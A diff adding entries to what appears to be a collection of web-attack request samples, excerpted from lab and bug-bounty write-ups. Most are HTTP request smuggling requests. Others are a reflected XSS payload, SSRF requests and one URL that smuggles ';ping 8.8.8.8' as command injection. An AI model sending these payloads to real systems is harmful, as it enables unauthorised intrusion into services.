@@ -317,3 +317,123 @@ Transfer-Encoding: chunked
 SMUGGLED
 0
 ```
+
+## 20. Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /sso/api/check-email/ HTTP/1.1
+Host: xyz.com
+Content-Length: 5
+hello
+```
+
+## 21. Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST / HTTP/1.1
+Host: xyz.com
+Transfer-Encoding: chunked
+5
+hello
+0
+```
+
+## 22. Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST / HTTP/1.1
+Host: ...
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 42
+Transfer-Encoding: chunked
+0
+```
+
+## 23. Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET / HTTP/1.1
+Host: ...
+```
+
+## 24. Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /notfound HTTP/1.1
+X-ANYTHING: X
+GET / HTTP/1.1
+Host: …
+```
+
+## 25. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /api HTTP/1.1 
+Host: website.com 
+Transfer-Encoding: chunked  
+4 
+data
+0
+```
+
+## 26. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST / HTTP/1.1 
+Host: website.com 
+Content-length: 58 
+Transfer Encoding: chunked  
+0
+POST /search HTTP/1.1 
+Host: website.com
+search=exploit
+```
+
+## 27. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+HMACSHA256(   
+  base64UrlEncode(header) + "." +
+  base64UrlEncode(payload),
+  your-256-bit-secret)
+```
+
+## 28. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+https://vulnerable.com/comment?message=<script>alert(1)</script>
+<p>Comment: <script>alert(1)</script></p>
+```
+
+## 29. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /product/stock/?url=http://api.stockwebsite.com HTTP/1.1
+Host: vulnerable.com
+```
+
+## 30. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /product/stock/?url=http://api.stockwebsite.com HTTP/1.1
+Host: vulnerable.com
+```
+
+## 31. How Bug Bounty Hunters Find Complex Vulnerabilities
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+GET /product/stock/?url=http://vulnerable.com/delete?filename=document.txt;ping 8.8.8.8 HTTP/1.1
+Host: vulnerable.com
+```
